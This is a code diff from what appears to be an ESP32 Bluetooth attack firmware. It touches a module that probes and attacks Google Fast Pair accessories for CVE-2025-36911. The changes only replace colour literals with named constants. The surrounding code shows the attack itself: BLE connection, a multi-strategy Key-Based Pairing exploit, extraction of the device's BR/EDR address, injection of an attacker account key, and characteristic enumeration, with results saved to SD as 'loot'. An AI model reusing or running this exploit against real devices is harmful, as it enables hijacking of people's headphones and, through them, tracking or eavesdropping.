@@ -178,9 +178,9 @@ static const char* wpResultStr(uint8_t r) {
 
 static uint16_t wpResultColor(uint8_t r) {
     switch (r) {
-        case WPR_NO_CHAR:     return 0x07E0;   // Green
-        case WPR_EXPOSED:     return 0xFFE0;   // Yellow
-        case WPR_VULNERABLE:  return 0xF800;   // Red
+        case WPR_NO_CHAR:     return HALEHOUND_GREEN_OK;   // Green
+        case WPR_EXPOSED:     return HALEHOUND_YELLOW;   // Yellow
+        case WPR_VULNERABLE:  return HALEHOUND_RED;   // Red
         default:              return HALEHOUND_GUNMETAL;
     }
 }
@@ -349,7 +349,7 @@ static void wpDrawResult() {
             tft.setCursor(10, y + 14);
             tft.print("request outside pair mode");
             tft.setCursor(10, y + 30);
-            tft.setTextColor(0xF800);
+            tft.setTextColor(HALEHOUND_RED);
             tft.print("CVE-2025-36911 CONFIRMED");
             break;
         case WPR_EXPOSED:
@@ -358,7 +358,7 @@ static void wpDrawResult() {
             tft.setCursor(10, y + 14);
             tft.print("outside pairing mode.");
             tft.setCursor(10, y + 30);
-            tft.setTextColor(0xFFE0);
+            tft.setTextColor(HALEHOUND_YELLOW);
             tft.print("Potentially vulnerable");
             break;
         case WPR_NO_CHAR:
@@ -367,7 +367,7 @@ static void wpDrawResult() {
             tft.setCursor(10, y + 14);
             tft.print("KBP char not exposed.");
             tft.setCursor(10, y + 30);
-            tft.setTextColor(0x07E0);
+            tft.setTextColor(HALEHOUND_GREEN_OK);
             tft.print("Appears patched");
             break;
         case WPR_NO_SERVICE:
@@ -391,7 +391,7 @@ static void wpDrawResult() {
     tft.print("BACK");
 
     if (d.result == WPR_EXPOSED || d.result == WPR_VULNERABLE) {
-        tft.fillRoundRect(140, SCREEN_HEIGHT - 34, 92, 26, 4, 0xF800);
+        tft.fillRoundRect(140, SCREEN_HEIGHT - 34, 92, 26, 4, HALEHOUND_RED);
         tft.drawRoundRect(139, SCREEN_HEIGHT - 35, 94, 28, 4, HALEHOUND_MAGENTA);
         tft.drawBitmap(146, SCREEN_HEIGHT - 29, bitmap_icon_sword, 16, 16, HALEHOUND_BLACK);
         tft.setTextColor(HALEHOUND_BLACK);
@@ -628,7 +628,7 @@ static void wpProbeDevice(int idx) {
 
     if (wpNotifRx) {
         d.result = WPR_VULNERABLE;
-        wpDrawProbeStatus(3, "RESPONSE RECEIVED!", 0xF800);
+        wpDrawProbeStatus(3, "RESPONSE RECEIVED!", HALEHOUND_RED);
         delay(500);
         #if CYD_DEBUG
         Serial.println("[WP] VULNERABLE — responded to KBP outside pairing mode!");
@@ -682,13 +682,13 @@ static void wpDrawAttackReport() {
     if (atkResultPage == 0) {
         // ─── Page 1: Summary ─────────────────────────────────────────
         tft.fillRect(0, 78, SCREEN_WIDTH, 16, HALEHOUND_DARK);
-        tft.setTextColor(0xF800);
+        tft.setTextColor(HALEHOUND_RED);
         tft.setCursor(5, 82);
         tft.print("ATTACK REPORT");
         tft.setTextColor(HALEHOUND_GUNMETAL);
         tft.setCursor(SCREEN_WIDTH - 24, 82);
         tft.print("1/2");
-        tft.drawLine(0, 94, SCREEN_WIDTH, 94, 0xF800);
+        tft.drawLine(0, 94, SCREEN_WIDTH, 94, HALEHOUND_RED);
 
         int y = 100;
         tft.setTextColor(HALEHOUND_MAGENTA);
@@ -703,8 +703,8 @@ static void wpDrawAttackReport() {
         // BR/EDR address — prominent
         if (wpAtkResult.hasBrEdr) {
             tft.fillRoundRect(5, y, SCREEN_WIDTH - 10, 28, 3, HALEHOUND_DARK);
-            tft.drawRoundRect(4, y - 1, SCREEN_WIDTH - 8, 30, 3, 0xF800);
-            tft.setTextColor(0xF800);
+            tft.drawRoundRect(4, y - 1, SCREEN_WIDTH - 8, 30, 3, HALEHOUND_RED);
+            tft.setTextColor(HALEHOUND_RED);
             tft.setCursor(10, y + 3);
             tft.print("BR/EDR:");
             char brStr[20];
@@ -735,7 +735,7 @@ static void wpDrawAttackReport() {
             tft.print(wpStrategies[s].name);
             tft.setCursor(130, y);
             if (wpAtkResult.strategyResults[s] == 2) {
-                tft.setTextColor(0x07E0);
+                tft.setTextColor(HALEHOUND_GREEN_OK);
                 tft.print("HIT");
             } else if (wpAtkResult.strategyResults[s] == 1) {
                 tft.setTextColor(HALEHOUND_GUNMETAL);
@@ -752,7 +752,7 @@ static void wpDrawAttackReport() {
         tft.setCursor(5, y);
         tft.print("Phase 2: ");
         if (wpAtkResult.acctKeyWritten) {
-            tft.setTextColor(0x07E0);
+            tft.setTextColor(HALEHOUND_GREEN_OK);
             tft.print("Key INJECTED");
         } else {
             tft.setTextColor(HALEHOUND_GUNMETAL);
@@ -770,19 +770,19 @@ static void wpDrawAttackReport() {
         if (wpAtkResult.hasFirmware) intelCount++;
         char intelStr[16];
         snprintf(intelStr, sizeof(intelStr), "%d chars found", intelCount);
-        tft.setTextColor(intelCount > 0 ? 0x07E0 : HALEHOUND_GUNMETAL);
+        tft.setTextColor(intelCount > 0 ? HALEHOUND_GREEN_OK : HALEHOUND_GUNMETAL);
         tft.print(intelStr);
 
     } else {
         // ─── Page 2: Raw Data ────────────────────────────────────────
         tft.fillRect(0, 78, SCREEN_WIDTH, 16, HALEHOUND_DARK);
-        tft.setTextColor(0xF800);
+        tft.setTextColor(HALEHOUND_RED);
         tft.setCursor(5, 82);
         tft.print("RAW INTEL");
         tft.setTextColor(HALEHOUND_GUNMETAL);
         tft.setCursor(SCREEN_WIDTH - 24, 82);
         tft.print("2/2");
-        tft.drawLine(0, 94, SCREEN_WIDTH, 94, 0xF800);
+        tft.drawLine(0, 94, SCREEN_WIDTH, 94, HALEHOUND_RED);
 
         int y = 100;
         tft.setTextColor(HALEHOUND_MAGENTA);
@@ -820,7 +820,7 @@ static void wpDrawAttackReport() {
         y += 12;
 
         if (wpAtkResult.acctKeyWritten) {
-            tft.drawBitmap(SCREEN_WIDTH - 22, y - 10, bitmap_icon_key, 16, 16, 0x07E0);
+            tft.drawBitmap(SCREEN_WIDTH - 22, y - 10, bitmap_icon_key, 16, 16, HALEHOUND_GREEN_OK);
             char hexLine[42];
             for (int row = 0; row < 2; row++) {
                 int pos = 0;
@@ -902,7 +902,7 @@ static void wpSaveLoot() {
     FPDevice& d = wpDevs[wpProbeIdx];
 
     // Visual feedback — flash save button green immediately
-    tft.fillRoundRect(5, SCREEN_HEIGHT - 34, 70, 26, 4, 0x07E0);
+    tft.fillRoundRect(5, SCREEN_HEIGHT - 34, 70, 26, 4, HALEHOUND_GREEN_OK);
     tft.setTextColor(TFT_BLACK);
     tft.setCursor(15, SCREEN_HEIGHT - 25);
     tft.print("SAVING");
@@ -937,7 +937,7 @@ static void wpSaveLoot() {
             Serial.printf("[WP-SAVE] SD FAILED — heap: %u\n", ESP.getFreeHeap());
             #endif
             tft.fillRect(5, SCREEN_HEIGHT - 55, SCREEN_WIDTH - 10, 14, HALEHOUND_BLACK);
-            tft.setTextColor(0xF800);
+            tft.setTextColor(HALEHOUND_RED);
             tft.setCursor(10, SCREEN_HEIGHT - 52);
             tft.print("SD card not found!");
             SD.end();
@@ -962,7 +962,7 @@ static void wpSaveLoot() {
     File f = SD.open(fname, FILE_WRITE);
     if (!f) {
         tft.fillRect(5, SCREEN_HEIGHT - 55, SCREEN_WIDTH - 10, 14, HALEHOUND_BLACK);
-        tft.setTextColor(0xF800);
+        tft.setTextColor(HALEHOUND_RED);
         tft.setCursor(10, SCREEN_HEIGHT - 52);
         tft.print("File write failed!");
         SD.end();
@@ -1041,7 +1041,7 @@ static void wpSaveLoot() {
 
     // Show save confirmation on screen
     tft.fillRect(5, SCREEN_HEIGHT - 55, SCREEN_WIDTH - 10, 14, HALEHOUND_BLACK);
-    tft.setTextColor(0x07E0);
+    tft.setTextColor(HALEHOUND_GREEN_OK);
     tft.setCursor(10, SCREEN_HEIGHT - 52);
     tft.print("Saved: ");
     char shortName[28];
@@ -1063,13 +1063,13 @@ static void wpRunAttack() {
     // Draw attack UI
     tft.fillRect(0, 78, SCREEN_WIDTH, SCREEN_HEIGHT - 78, HALEHOUND_BLACK);
     tft.fillRect(0, 78, SCREEN_WIDTH, 16, HALEHOUND_DARK);
-    tft.setTextColor(0xF800);
+    tft.setTextColor(HALEHOUND_RED);
     tft.setCursor(5, 82);
     tft.print("ATTACKING: ");
     tft.setTextColor(HALEHOUND_HOTPINK);
     String atkName = String(d.name).substring(0, 16);
     tft.print(atkName);
-    tft.drawLine(0, 94, SCREEN_WIDTH, 94, 0xF800);
+    tft.drawLine(0, 94, SCREEN_WIDTH, 94, HALEHOUND_RED);
 
     if (pWpScan) pWpScan->stop();
 
@@ -1100,7 +1100,7 @@ static void wpRunAttack() {
 
         pWpClient = BLEDevice::createClient();
         if (!pWpClient) {
-            wpAtkAddLog("Client create FAILED", 0xF800);
+            wpAtkAddLog("Client create FAILED", HALEHOUND_RED);
             wpDrawAtkLog();
             delay(2000);
             inAttack = false;
@@ -1122,7 +1122,7 @@ static void wpRunAttack() {
             connected = pWpClient->connect(addr, d.addrType);
         }
         if (!connected) {
-            wpAtkAddLog("Connection FAILED x3", 0xF800);
+            wpAtkAddLog("Connection FAILED x3", HALEHOUND_RED);
             wpDrawAtkLog();
             delay(2000);
             inAttack = false;
@@ -1143,7 +1143,7 @@ static void wpRunAttack() {
     if (!pSvc) pSvc = pWpClient->getService(wpFpUUID16);
 
     if (!pSvc) {
-        wpAtkAddLog("FP service NOT FOUND", 0xF800);
+        wpAtkAddLog("FP service NOT FOUND", HALEHOUND_RED);
         wpDrawAtkLog();
         pWpClient->disconnect();
         delay(2000);
@@ -1159,7 +1159,7 @@ static void wpRunAttack() {
     // Find KBP characteristic
     BLERemoteCharacteristic* pKbp = pSvc->getCharacteristic(wpKbpUUID);
     if (!pKbp) {
-        wpAtkAddLog("KBP char NOT FOUND", 0xF800);
+        wpAtkAddLog("KBP char NOT FOUND", HALEHOUND_RED);
         wpDrawAtkLog();
         pWpClient->disconnect();
         delay(2000);
@@ -1186,7 +1186,7 @@ static void wpRunAttack() {
     BLEUUID uuidFwRev((uint16_t)0x2A26);
 
     // ─── Phase 1: Multi-Strategy KBP Exploit ─────────────────────
-    wpAtkAddLog("--- PHASE 1: KBP EXPLOIT ---", 0xF800);
+    wpAtkAddLog("--- PHASE 1: KBP EXPLOIT ---", HALEHOUND_RED);
     wpDrawAtkLog();
 
     uint8_t addrBytes[6];
@@ -1224,7 +1224,7 @@ static void wpRunAttack() {
         if (wpNotifRx) {
             wpAtkResult.strategyResults[s] = 2;
             snprintf(logBuf, sizeof(logBuf), "  RESPONSE! %d bytes", (int)wpNotifLen);
-            wpAtkAddLog(logBuf, 0x07E0);
+            wpAtkAddLog(logBuf, HALEHOUND_GREEN_OK);
             wpDrawAtkLog();
 
             if (wpAtkResult.strategyUsed < 0) {
@@ -1240,7 +1240,7 @@ static void wpRunAttack() {
                              wpAtkResult.brEdrAddr[0], wpAtkResult.brEdrAddr[1],
                              wpAtkResult.brEdrAddr[2], wpAtkResult.brEdrAddr[3],
                              wpAtkResult.brEdrAddr[4], wpAtkResult.brEdrAddr[5]);
-                    wpAtkAddLog(brStr, 0xF800);
+                    wpAtkAddLog(brStr, HALEHOUND_RED);
                     wpDrawAtkLog();
                 }
             }
@@ -1256,7 +1256,7 @@ static void wpRunAttack() {
     wpAtkResult.phase1Done = true;
 
     // ─── Phase 2: Account Key Injection ──────────────────────────
-    wpAtkAddLog("--- PHASE 2: ACCT KEY ---", 0xF800);
+    wpAtkAddLog("--- PHASE 2: ACCT KEY ---", HALEHOUND_RED);
     wpDrawAtkLog();
 
     BLERemoteCharacteristic* pAcctKey = pSvc->getCharacteristic(uuidAcctKey);
@@ -1275,7 +1275,7 @@ static void wpRunAttack() {
         }
 
         wpAtkResult.acctKeyWritten = true;
-        wpAtkAddLog("Account Key INJECTED!", 0x07E0);
+        wpAtkAddLog("Account Key INJECTED!", HALEHOUND_GREEN_OK);
         wpDrawAtkLog();
     } else {
         wpAtkAddLog("AcctKey char not found", HALEHOUND_GUNMETAL);
@@ -1285,7 +1285,7 @@ static void wpRunAttack() {
     wpAtkResult.phase2Done = true;
 
     // ─── Phase 3: Characteristic Enumeration ─────────────────────
-    wpAtkAddLog("--- PHASE 3: INTEL ---", 0xF800);
+    wpAtkAddLog("--- PHASE 3: INTEL ---", HALEHOUND_RED);
     wpDrawAtkLog();
 
     // Passkey char
@@ -1351,7 +1351,7 @@ static void wpRunAttack() {
     // Disconnect
     pWpClient->disconnect();
 
-    wpAtkAddLog("=== ATTACK COMPLETE ===", 0xF800);
+    wpAtkAddLog("=== ATTACK COMPLETE ===", HALEHOUND_RED);
     wpDrawAtkLog();
     delay(1500);
 
